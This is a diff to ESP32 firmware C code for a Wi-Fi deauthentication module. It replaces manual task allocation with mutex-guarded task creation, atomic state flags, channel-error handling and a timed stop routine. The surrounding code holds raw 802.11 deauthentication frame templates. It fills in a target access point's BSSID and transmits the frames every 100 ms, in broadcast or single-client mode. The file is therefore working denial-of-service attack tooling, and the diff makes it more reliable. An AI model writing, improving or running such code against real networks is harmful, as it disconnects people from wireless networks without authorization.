@@ -22,6 +22,7 @@
 #include "esp_log.h"
 #include "esp_wifi.h"
 #include "freertos/FreeRTOS.h"
+#include "freertos/semphr.h"
 #include "freertos/task.h"
 #include "sys_prio.h"
 
@@ -29,15 +30,17 @@
 
 static const char *TAG = "WIFI_DEAUTHER";
 
-#define DEAUTHER_STACK_SIZE     4096
-#define DEAUTHER_TASK_PRIORITY  SYS_PRIO_SERVICE_HI
-#define DEAUTHER_DELAY_MS       100
-#define DEAUTHER_STOP_MARGIN_MS 50
-#define DEAUTH_FRAME_LEN        26
-#define DEAUTH_SOURCE_OFFSET    10
-#define DEAUTH_BSSID_OFFSET     16
-#define BSSID_LEN               6
-#define MAC_LEN                 6
+#define DEAUTHER_STACK_DEPTH     4096U
+#define DEAUTHER_STACK_BYTES     (DEAUTHER_STACK_DEPTH * sizeof(StackType_t))
+#define DEAUTHER_TASK_PRIORITY   SYS_PRIO_SERVICE_HI
+#define DEAUTHER_DELAY_MS        100
+#define DEAUTHER_STOP_TIMEOUT_MS 1000U
+#define DEAUTHER_STOP_POLL_MS    10U
+#define DEAUTH_FRAME_LEN         26
+#define DEAUTH_SOURCE_OFFSET     10
+#define DEAUTH_BSSID_OFFSET      16
+#define BSSID_LEN                6
+#define MAC_LEN                  6
 
 static const uint8_t DEAUTH_FRAME_INVALID_AUTH[] = {
     0xc0, 0x00, 0x3a, 0x01, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0x00, 0x00, 0x00,
@@ -51,10 +54,12 @@ static const uint8_t DEAUTH_FRAME_CLASS3[] = {0xc0, 0x00, 0x3a, 0x01, 0xff, 0xff
                                               0xff, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
                                               0x00, 0x00, 0x00, 0x00, 0xf0, 0xff, 0x07, 0x00};
 
-static TaskHandle_t s_deauth_task_handle = NULL;
-static StackType_t *s_deauth_task_stack = NULL;
-static StaticTask_t *s_deauth_task_tcb = NULL;
 static atomic_bool s_is_running = false;
+static atomic_bool s_task_alive = false;
+
+static StaticSemaphore_t s_deauth_mutex_storage;
+static SemaphoreHandle_t s_deauth_mutex = NULL;
+static portMUX_TYPE s_deauth_mutex_init_lock = portMUX_INITIALIZER_UNLOCKED;
 
 static wifi_ap_record_t s_target_ap;
 static wifi_deauther_frame_type_t s_type;
@@ -62,8 +67,18 @@ static bool s_is_broadcast;
 static bool s_has_client = false;
 static uint8_t s_target_client[MAC_LEN];
 
+static SemaphoreHandle_t get_deauth_mutex(void);
 static const uint8_t *get_deauth_frame_template(wifi_deauther_frame_type_t type);
 static void deauth_task(void *pvParameters);
+
+static SemaphoreHandle_t get_deauth_mutex(void) {
+  portENTER_CRITICAL(&s_deauth_mutex_init_lock);
+  if (s_deauth_mutex == NULL)
+    s_deauth_mutex = xSemaphoreCreateMutexStatic(&s_deauth_mutex_storage);
+  SemaphoreHandle_t mutex = s_deauth_mutex;
+  portEXIT_CRITICAL(&s_deauth_mutex_init_lock);
+  return mutex;
+}
 
 esp_err_t wifi_deauther_send_capture_frame(const uint8_t *bssid, uint8_t channel) {
   if (bssid == NULL || channel == 0)
@@ -170,71 +185,57 @@ void wifi_deauther_send_association_request(const wifi_ap_record_t *ap_record) {
 bool wifi_deauther_start(const wifi_ap_record_t *ap_record,
                          wifi_deauther_frame_type_t type,
                          bool is_broadcast) {
-  if (s_is_running)
-    return false;
-  if (ap_record == NULL)
+  if (ap_record == NULL || ap_record->primary == 0)
     return false;
 
-  if (s_deauth_task_stack != NULL) {
-    free(s_deauth_task_stack);
-    s_deauth_task_stack = NULL;
-  }
-  if (s_deauth_task_tcb != NULL) {
-    free(s_deauth_task_tcb);
-    s_deauth_task_tcb = NULL;
+  SemaphoreHandle_t mutex = get_deauth_mutex();
+  if (mutex == NULL || xSemaphoreTake(mutex, portMAX_DELAY) != pdTRUE)
+    return false;
+  if (atomic_load(&s_is_running) || atomic_load(&s_task_alive)) {
+    xSemaphoreGive(mutex);
+    return false;
   }
 
   memcpy(&s_target_ap, ap_record, sizeof(wifi_ap_record_t));
   s_type = type;
   s_is_broadcast = is_broadcast;
   s_has_client = false;
-  s_is_running = true;
 
-  s_deauth_task_stack =
-      (StackType_t *)heap_caps_malloc(DEAUTHER_STACK_SIZE * sizeof(StackType_t), MALLOC_CAP_SPIRAM);
-  s_deauth_task_tcb =
-      (StaticTask_t *)heap_caps_malloc(sizeof(StaticTask_t), MALLOC_CAP_INTERNAL | MALLOC_CAP_8BIT);
-
-  if (s_deauth_task_stack == NULL || s_deauth_task_tcb == NULL) {
-    ESP_LOGE(TAG, "Failed to alloc Deauther Task PSRAM");
-    if (s_deauth_task_stack != NULL) {
-      free(s_deauth_task_stack);
-      s_deauth_task_stack = NULL;
-    }
-    if (s_deauth_task_tcb != NULL) {
-      free(s_deauth_task_tcb);
-      s_deauth_task_tcb = NULL;
-    }
-    s_is_running = false;
+  atomic_store(&s_task_alive, true);
+  atomic_store(&s_is_running, true);
+  TaskHandle_t task_handle = NULL;
+  BaseType_t task_result = xTaskCreatePinnedToCoreWithCaps(deauth_task,
+                                                           "deauth_task",
+                                                           DEAUTHER_STACK_BYTES,
+                                                           NULL,
+                                                           DEAUTHER_TASK_PRIORITY,
+                                                           &task_handle,
+                                                           SYS_CORE_MAIN,
+                                                           MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+  if (task_result != pdPASS || task_handle == NULL) {
+    ESP_LOGE(TAG, "Failed to create Deauther task");
+    atomic_store(&s_is_running, false);
+    atomic_store(&s_task_alive, false);
+    xSemaphoreGive(mutex);
     return false;
   }
 
-  s_deauth_task_handle = xTaskCreateStatic(deauth_task,
-                                           "deauth_task",
-                                           DEAUTHER_STACK_SIZE,
-                                           NULL,
-                                           DEAUTHER_TASK_PRIORITY,
-                                           s_deauth_task_stack,
-                                           s_deauth_task_tcb);
-
-  return (s_deauth_task_handle != NULL);
+  xSemaphoreGive(mutex);
+  return true;
 }
 
 bool wifi_deauther_start_targeted(const wifi_ap_record_t *ap_record,
                                   const uint8_t client_mac[6],
                                   wifi_deauther_frame_type_t type) {
-  if (s_is_running)
-    return false;
-  if (ap_record == NULL || client_mac == NULL)
+  if (ap_record == NULL || ap_record->primary == 0 || client_mac == NULL)
     return false;
 
-  if (s_deauth_task_stack != NULL) {
-    free(s_deauth_task_stack);
-    s_deauth_task_stack = NULL;
-  }
-  if (s_deauth_task_tcb != NULL) {
-    free(s_deauth_task_tcb);
-    s_deauth_task_tcb = NULL;
+  SemaphoreHandle_t mutex = get_deauth_mutex();
+  if (mutex == NULL || xSemaphoreTake(mutex, portMAX_DELAY) != pdTRUE)
+    return false;
+  if (atomic_load(&s_is_running) || atomic_load(&s_task_alive)) {
+    xSemaphoreGive(mutex);
+    return false;
   }
 
   memcpy(&s_target_ap, ap_record, sizeof(wifi_ap_record_t));
@@ -242,43 +243,49 @@ bool wifi_deauther_start_targeted(const wifi_ap_record_t *ap_record,
   s_type = type;
   s_is_broadcast = false;
   s_has_client = true;
-  s_is_running = true;
-
-  s_deauth_task_stack =
-      (StackType_t *)heap_caps_malloc(DEAUTHER_STACK_SIZE * sizeof(StackType_t), MALLOC_CAP_SPIRAM);
-  s_deauth_task_tcb =
-      (StaticTask_t *)heap_caps_malloc(sizeof(StaticTask_t), MALLOC_CAP_INTERNAL | MALLOC_CAP_8BIT);
-
-  if (s_deauth_task_stack == NULL || s_deauth_task_tcb == NULL) {
-    ESP_LOGE(TAG, "Failed to alloc Deauther Task PSRAM");
-    if (s_deauth_task_stack != NULL) {
-      free(s_deauth_task_stack);
-      s_deauth_task_stack = NULL;
-    }
-    if (s_deauth_task_tcb != NULL) {
-      free(s_deauth_task_tcb);
-      s_deauth_task_tcb = NULL;
-    }
-    s_is_running = false;
+  atomic_store(&s_task_alive, true);
+  atomic_store(&s_is_running, true);
+  TaskHandle_t task_handle = NULL;
+  BaseType_t task_result = xTaskCreatePinnedToCoreWithCaps(deauth_task,
+                                                           "deauth_task",
+                                                           DEAUTHER_STACK_BYTES,
+                                                           NULL,
+                                                           DEAUTHER_TASK_PRIORITY,
+                                                           &task_handle,
+                                                           SYS_CORE_MAIN,
+                                                           MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+  if (task_result != pdPASS || task_handle == NULL) {
+    ESP_LOGE(TAG, "Failed to create targeted Deauther task");
+    atomic_store(&s_is_running, false);
+    atomic_store(&s_task_alive, false);
+    xSemaphoreGive(mutex);
     return false;
   }
 
-  s_deauth_task_handle = xTaskCreateStatic(deauth_task,
-                                           "deauth_task",
-                                           DEAUTHER_STACK_SIZE,
-                                           NULL,
-                                           DEAUTHER_TASK_PRIORITY,
-                                           s_deauth_task_stack,
-                                           s_deauth_task_tcb);
-
-  return (s_deauth_task_handle != NULL);
+  xSemaphoreGive(mutex);
+  return true;
 }
 
 void wifi_deauther_stop(void) {
-  if (s_is_running) {
-    s_is_running = false;
-    vTaskDelay(pdMS_TO_TICKS(DEAUTHER_DELAY_MS + DEAUTHER_STOP_MARGIN_MS));
-  }
+  SemaphoreHandle_t mutex = get_deauth_mutex();
+  if (mutex == NULL || xSemaphoreTake(mutex, portMAX_DELAY) != pdTRUE)
+    return;
+  bool was_active = atomic_exchange(&s_is_running, false);
+  bool task_alive = atomic_load(&s_task_alive);
+  xSemaphoreGive(mutex);
+
+  if (!was_active && !task_alive)
+    return;
+
+  TickType_t start_tick = xTaskGetTickCount();
+  TickType_t timeout_ticks = pdMS_TO_TICKS(DEAUTHER_STOP_TIMEOUT_MS);
+  while (atomic_load(&s_task_alive) && (xTaskGetTickCount() - start_tick) < timeout_ticks)
+    vTaskDelay(pdMS_TO_TICKS(DEAUTHER_STOP_POLL_MS));
+
+  if (atomic_load(&s_task_alive))
+    ESP_LOGW(TAG,
+             "Deauther task did not stop within %u ms; retaining task memory",
+             DEAUTHER_STOP_TIMEOUT_MS);
 }
 
 bool wifi_deauther_is_running(void) {
@@ -303,6 +310,7 @@ static const uint8_t *get_deauth_frame_template(wifi_deauther_frame_type_t type)
 }
 
 static void deauth_task(void *pvParameters) {
+  (void)pvParameters;
   ESP_LOGI(TAG, "Deauther Task Started");
   led_blink_green();
 
@@ -322,21 +330,40 @@ static void deauth_task(void *pvParameters) {
   memcpy(&frame[10], s_target_ap.bssid, BSSID_LEN);
   memcpy(&frame[16], s_target_ap.bssid, BSSID_LEN);
 
-  esp_wifi_set_channel(s_target_ap.primary, WIFI_SECOND_CHAN_NONE);
+  esp_err_t channel_error = esp_wifi_set_channel(s_target_ap.primary, WIFI_SECOND_CHAN_NONE);
+  if (channel_error != ESP_OK) {
+    ESP_LOGE(TAG, "Failed to set deauth channel: %s", esp_err_to_name(channel_error));
+    atomic_store(&s_is_running, false);
+    atomic_store(&s_task_alive, false);
+    vTaskDeleteWithCaps(NULL);
+    return;
+  }
 
-  while (s_is_running) {
+  while (atomic_load(&s_is_running)) {
     wifi_second_chan_t second;
-    uint8_t current_channel;
-    esp_wifi_get_channel(&current_channel, &second);
+    uint8_t current_channel = 0;
+    esp_err_t channel_read_error = esp_wifi_get_channel(&current_channel, &second);
+    if (channel_read_error != ESP_OK) {
+      ESP_LOGD(
+          TAG, "Failed to read current Wi-Fi channel: %s", esp_err_to_name(channel_read_error));
+      vTaskDelay(pdMS_TO_TICKS(DEAUTHER_DELAY_MS));
+      continue;
+    }
     if (current_channel != s_target_ap.primary) {
-      esp_wifi_set_channel(s_target_ap.primary, WIFI_SECOND_CHAN_NONE);
+      channel_error = esp_wifi_set_channel(s_target_ap.primary, WIFI_SECOND_CHAN_NONE);
+      if (channel_error != ESP_OK) {
+        ESP_LOGW(TAG, "Failed to restore deauth channel: %s", esp_err_to_name(channel_error));
+        atomic_store(&s_is_running, false);
+        break;
+      }
     }
 
     wifi_deauther_send_raw_frame(frame, DEAUTH_FRAME_LEN);
     vTaskDelay(pdMS_TO_TICKS(DEAUTHER_DELAY_MS));
   }
 
-  s_deauth_task_handle = NULL;
+  atomic_store(&s_is_running, false);
+  atomic_store(&s_task_alive, false);
   ESP_LOGI(TAG, "Deauther Task Ended");
-  vTaskDelete(NULL);
+  vTaskDeleteWithCaps(NULL);
 }
